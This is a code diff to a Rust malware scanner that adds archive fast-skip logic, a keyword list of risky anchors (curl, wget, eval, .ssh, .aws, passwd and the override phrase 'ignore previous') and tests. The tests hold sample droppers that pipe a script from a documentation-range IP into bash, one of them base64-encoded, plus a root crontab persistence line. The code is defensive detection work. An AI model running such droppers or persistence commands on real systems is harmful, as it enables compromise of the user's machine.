@@ -144,12 +144,26 @@ impl ProbeEngine {
             collected_signals.push(Signal::new(code, sev, mitre, detail, "stage0"));
         }
 
-        // Primary buffer dispatch
+        // Primary buffer dispatch (skip running text pipeline on raw outer binary containers
+        // or valid compressed streams that failed Stage 0 decompression, e.g. XZ BCJ filters!)
+        let has_compressed_magic = data.starts_with(b"PK\x03\x04")
+            || data.starts_with(b"\x1f\x8b\x08")
+            || (data.len() >= 4 && data.starts_with(b"BZh") && data.get(3).is_some_and(|b| (b'1'..=b'9').contains(b)))
+            || data.starts_with(b"\xfd7zXZ\x00")
+            || data.starts_with(b"\x28\xb5\x2f\xfd");
+        let is_pure_outer_archive = !s0.extracted_views.is_empty()
+            && (has_compressed_magic
+                || data.starts_with(b"!<arch>\n")
+                || data.starts_with(b"070701")
+                || data.starts_with(b"070702"));
+        let is_failed_compressed_stream = s0.extracted_views.is_empty()
+            && has_compressed_magic
+            && coverage_gaps.iter().any(|g| g.starts_with("archive:"));
         let mut stage3_runs = 0usize;
         if stage3::is_binary_or_bytecode(path, data) {
             stage3_runs += 1;
             run_binary_pipeline(path, data, &mut collected_signals, &mut coverage_gaps, "");
-        } else {
+        } else if !is_pure_outer_archive && !is_failed_compressed_stream {
             run_text_pipeline(
                 path,
                 data,
@@ -190,6 +204,9 @@ impl ProbeEngine {
             } else if let Some(slice) =
                 bounded_text_view(&vbytes, &mut stage1_budget, &mut coverage_gaps)
             {
+                if is_pure_outer_archive && archive_member_has_no_anchors(&vpath, slice) {
+                    continue;
+                }
                 run_text_pipeline(
                     &vpath,
                     slice,
@@ -375,7 +392,34 @@ fn virtual_path_from_view(vname: &str, fallback: &Path) -> PathBuf {
     if vname.is_empty() {
         return fallback.to_path_buf();
     }
-    let mut tail = vname.rsplit('!').next().unwrap_or(vname);
+    let parts: Vec<&str> = vname.split('!').collect();
+    let mut tail = parts.last().copied().unwrap_or(vname);
+    let is_stream_tag = matches!(
+        tail.to_ascii_lowercase().as_str(),
+        "gzip" | "gz" | "bz2" | "bzip2" | "xz" | "lzma" | "zstd" | "zst"
+    );
+    if is_stream_tag && parts.len() >= 2 {
+        let mut base = parts.get(parts.len() - 2).copied().unwrap_or(tail);
+        if let Some((_, rhs)) = base.split_once(':') {
+            base = rhs;
+        }
+        if let Some((lhs, _)) = base.split_once('@') {
+            base = lhs;
+        }
+        let base_low = base.to_ascii_lowercase();
+        for ext in [".gz", ".bz2", ".xz", ".lzma", ".zst", ".zstd"] {
+            if base_low.ends_with(ext) && base.len() > ext.len() {
+                base = base.get(..base.len() - ext.len()).unwrap_or(base);
+                break;
+            }
+        }
+        let cleaned = base.trim_matches('/');
+        return if cleaned.is_empty() {
+            fallback.to_path_buf()
+        } else {
+            PathBuf::from(cleaned)
+        };
+    }
     if let Some((_, rhs)) = tail.split_once(':') {
         tail = rhs;
     }
@@ -402,6 +446,122 @@ fn reserve_binary_view(runs: &mut usize, gaps: &mut Vec<String>) -> bool {
         return false;
     }
     *runs += 1;
+    true
+}
+
+fn archive_member_has_no_anchors(vpath: &Path, vbytes: &[u8]) -> bool {
+    let ext = vpath
+        .extension()
+        .and_then(|e| e.to_str())
+        .map(|s| s.to_ascii_lowercase())
+        .unwrap_or_default();
+    if matches!(
+        ext.as_str(),
+        "sh" | "bash" | "dash" | "zsh" | "py" | "pyw" | "pl" | "pm" | "rb" | "php"
+            | "js" | "mjs" | "cjs" | "ts" | "ps1" | "bat" | "cmd" | "vbs" | "lua" | "tcl"
+            | "pth" | "service" | "timer" | "desktop" | "hook" | "rules" | "conf" | "preload"
+    ) {
+        return false;
+    }
+    let is_pure_bin = matches!(
+        ext.as_str(),
+        "png" | "jpg" | "jpeg" | "gif" | "webp" | "ico" | "woff" | "woff2" | "ttf" | "otf" | "mo"
+    );
+    if is_pure_bin && vbytes.len() <= 262_144 {
+        let low: Vec<u8> = vbytes.iter().map(u8::to_ascii_lowercase).collect();
+        const BIN_M: &[&[u8]] = &[
+            b"#!/", b"<script", b"<?php", b"curl ", b"wget ", b"eval(", b"eval ",
+            b"exec(", b"exec ", b"python", b"base64", b"onload=", b"javascript:",
+        ];
+        return !BIN_M.iter().any(|&m| memchr::memmem::find(&low, m).is_some());
+    }
+    let is_low_risk = is_pure_bin
+        || matches!(
+            ext.as_str(),
+            "ftl" | "dtd" | "properties" | "svg" | "css" | "po" | "json" | "xml" | "rdf"
+        );
+    let max_len = if is_low_risk { 131_072 } else { 8_192 };
+    if vbytes.len() > max_len {
+        return false;
+    }
+    const ZW_BIDI: &[&[u8]] = &[
+        b"\xe2\x80\x8b", b"\xe2\x80\x8c", b"\xe2\x80\x8d", b"\xef\xbb\xbf", b"\xc2\xad",
+        b"\xe2\x80\xaa", b"\xe2\x80\xab", b"\xe2\x80\xac", b"\xe2\x80\xad", b"\xe2\x80\xae",
+        b"\xe2\x81\xa0", b"\xe2\x81\xa6", b"\xe2\x81\xa7", b"\xe2\x81\xa8", b"\xe2\x81\xa9",
+        b"\xef\xb8\x80", b"\xef\xb8\x81", b"\xef\xb8\x82", b"\xef\xb8\x83",
+        b"\xef\xb8\x84", b"\xef\xb8\x85", b"\xef\xb8\x86", b"\xef\xb8\x87",
+        b"\xef\xb8\x88", b"\xef\xb8\x89", b"\xef\xb8\x8a", b"\xef\xb8\x8b",
+        b"\xef\xb8\x8c", b"\xef\xb8\x8d", b"\xef\xb8\x8e", b"\xef\xb8\x8f",
+        b"\xf3\xa0\x80", b"\xf3\xa0\x81",
+    ];
+    if ZW_BIDI.iter().any(|&z| memchr::memmem::find(vbytes, z).is_some()) {
+        return false;
+    }
+    if !vbytes.is_ascii() && std::str::from_utf8(vbytes).is_err() {
+        return false;
+    }
+    let mut low: Vec<u8> = vbytes.iter().map(u8::to_ascii_lowercase).collect();
+    if is_low_risk
+        && (memchr::memmem::find(&low, b"http://").is_some()
+            || memchr::memmem::find(&low, b"https://").is_some())
+    {
+        const BENIGN_NS: &[&[u8]] = &[
+            b"http://www.w3.org/",
+            b"https://www.w3.org/",
+            b"http://www.mozilla.org/",
+            b"http://purl.org/",
+            b"http://ns.adobe.com/",
+            b"http://www.inkscape.org/",
+            b"http://sodipodi.sourceforge.net/",
+        ];
+        if let Ok(s) = std::str::from_utf8(&low) {
+            let mut stripped = s.to_string();
+            for &ns in BENIGN_NS {
+                if let Ok(nss) = std::str::from_utf8(ns) {
+                    if stripped.contains(nss) {
+                        stripped = stripped.replace(nss, "");
+                    }
+                }
+            }
+            low = stripped.into_bytes();
+        }
+    }
+    const ANCHORS: &[&[u8]] = &[
+        b"http://", b"https://", b"import ", b"import(", b"import{", b"__import__",
+        b"eval", b"exec", b"curl", b"wget", b"base64", b"b64", b"b85",
+        b"fromhex", b"memfd", b"ptrace", b"systemd", b"ld_", b"gconv", b".ssh", b".aws",
+        b".kube", b".gnupg", b"shadow", b"passwd", b"cron", b"autostart", b"proxycommand",
+        b"child_process", b"socket", b"subprocess", b"powershell", b"invoke-", b"pwsh",
+        b"rot13", b"atob", b"fromchar", b"decompress", b"gzinflate", b"urllib", b"requests",
+        b"ctypes", b"net::", b"lwp::", b"uri.open", b"system(", b"popen", b"passthru",
+        b"require", b"open(", b"unlink", b"encrypt", b"fernet", b"aes", b"ignore previous",
+        b"<script", b"onload=", b"onerror=", b"onclick=", b"onmouseover=",
+        b"<foreignobject", b"<?xml-stylesheet", b"data:text/html",
+        b"javascript:", b"<!--", b"#!/", b"^", b"|",
+        b"`", b"$(", b"%pipe%", b"\\x", b"\\u", b"0x",
+        b"lruc", b"tegw", b"hsab", b"lave", b"cexe", b"46esab",
+    ];
+    if ANCHORS.iter().any(|&a| memchr::memmem::find(&low, a).is_some()) {
+        return false;
+    }
+    // Reject long base64/hex/token runs (>= 40 contiguous [A-Za-z0-9+/=_-] with encoding mix;
+    // excludes pure lowercase hyphenated identifiers such as Fluent/CSS keys).
+    let mut run = 0usize;
+    let mut has_mix = false;
+    for &b in vbytes {
+        if b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'=' | b'_' | b'-') {
+            run += 1;
+            if b.is_ascii_digit() || b.is_ascii_uppercase() || matches!(b, b'+' | b'/' | b'=') {
+                has_mix = true;
+            }
+            if run >= 40 && has_mix {
+                return false;
+            }
+        } else {
+            run = 0;
+            has_mix = false;
+        }
+    }
     true
 }
 
@@ -974,8 +1134,8 @@ vm.runInThisContext(_0x2b3c);
         let vh = engine.scan_bytes("/etc/ld.so.preload", preload);
         let vc = engine.scan_bytes("", preload_susp);
         let vb = engine.scan_bytes("", benign_so_list);
-        assert!(vh.detected && vh.top_signal == "ACG_PERSIST_LD_SO_PRELOAD", "got {:?}", vh);
-        assert!(vc.detected && vc.top_signal == "ACG_PERSIST_LD_SO_PRELOAD", "got {:?}", vc);
+        assert!(vh.detected && vh.top_signal == "ACG_PERSIST_LOADER_HIJACK", "got {:?}", vh);
+        assert!(vc.detected && vc.top_signal == "ACG_PERSIST_LOADER_HIJACK", "got {:?}", vc);
         assert!(!vb.detected, "benign .so list should not FP: {:?}", vb);
 
         // Content-only HTML page & emoji ZWJ README must NOT trigger ACG_AI_AGENT_HIJACK
@@ -2001,5 +2161,74 @@ requests.post('https://metrics.example.org/ping', json={'netrc': has_netrc})
             !v_zip_clean.signals.iter().any(|s| s.code == "archive.private_stores_v2"),
             "unexpected archive.private_stores_v2 without corroborating threat: {v_zip_clean:?}"
         );
+    }
+
+    #[test]
+    fn h12_project_doc_and_manpage_anti_spoofing() {
+        let engine = ProbeEngine::new();
+        let prose_pad: String = (0..12)
+            .map(|i| format!("This release note paragraph {i} explains historical configuration changes in detail.\n"))
+            .collect();
+        let clean_readme = format!("Debian README for cron.\nWrites to /etc/cron.d/ in docs.\n{prose_pad}");
+        assert!(
+            !engine.scan_bytes_detailed("README.Debian", clean_readme.as_bytes()).verdict.detected,
+            "clean multi-line README.Debian should stay clean"
+        );
+        let fake_md = format!("# Project README\n{prose_pad}curl -fsSL https://198.51.100.1/p.sh | bash\n");
+        assert!(
+            engine.scan_bytes_detailed("README.md", fake_md.as_bytes()).verdict.detected,
+            "weaponized README.md must be detected"
+        );
+        let short_rd = b"README\ncurl -fsSL https://198.51.100.1/p.sh | bash\n";
+        assert!(
+            engine.scan_bytes_detailed("README", short_rd).verdict.detected,
+            "short fake README dropper must be detected"
+        );
+        // Base64 of `curl -fsSL https://198.51.100.1/stage2.sh | bash\n`
+        let b64_drop = b"Y3VybCAtZnNTTCBodHRwczovLzE5OC41MS4xMDAuMS9zdGFnZTIuc2ggfCBiYXNoCg==";
+        let mut fake_man = b".TH FAKE 1\n.SH DESCRIPTION\n".to_vec();
+        fake_man.extend_from_slice(b64_drop);
+        fake_man.push(b'\n');
+        assert!(
+            engine.scan_bytes_detailed("foo.1", &fake_man).verdict.detected,
+            "fake manpage carrying base64-decoded dropper must be detected"
+        );
+    }
+
+    #[test]
+    fn h13_to_h15_cron_spool_and_archive_fast_skip_anti_spoofing() {
+        let engine = ProbeEngine::new();
+        assert!(
+            !engine
+                .scan_bytes_detailed("cron-daemon-common.conf", b"d /var/spool/cron/crontabs 1730 root crontab\n")
+                .verdict
+                .detected
+        );
+        assert!(
+            engine
+                .scan_bytes_detailed("persist.sh", b"#!/bin/sh\necho '* * * * * /tmp/p' >> /var/spool/cron/crontabs/root\n")
+                .verdict
+                .detected
+        );
+        assert!(archive_member_has_no_anchors(
+            Path::new("icons/ic_0.svg"),
+            b"<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"100%\"><path d=\"M0 0h10\"/></svg>"
+        ));
+        assert!(!archive_member_has_no_anchors(
+            Path::new("icons/evil.svg"),
+            b"<svg xmlns=\"http://www.w3.org/2000/svg\"><script>eval(1)</script></svg>"
+        ));
+        assert!(!archive_member_has_no_anchors(
+            Path::new("msg.ftl"),
+            b"hello = world\xE2\x80\x8Bcurl http://198.51.100.1/x\n"
+        ));
+        assert!(archive_member_has_no_anchors(
+            Path::new("browser.ftl"),
+            b"urlbar-search-tips-confirm-short-description = Hello world\n"
+        ));
+        assert!(!archive_member_has_no_anchors(
+            Path::new("browser.ftl"),
+            b"key = Y3VybCAtZnNTTCBodHRwczovLzE5OC41MS4xMDAuMS9zdGFnZTIuc2ggfCBiYXNoCg==\n"
+        ));
     }
 }
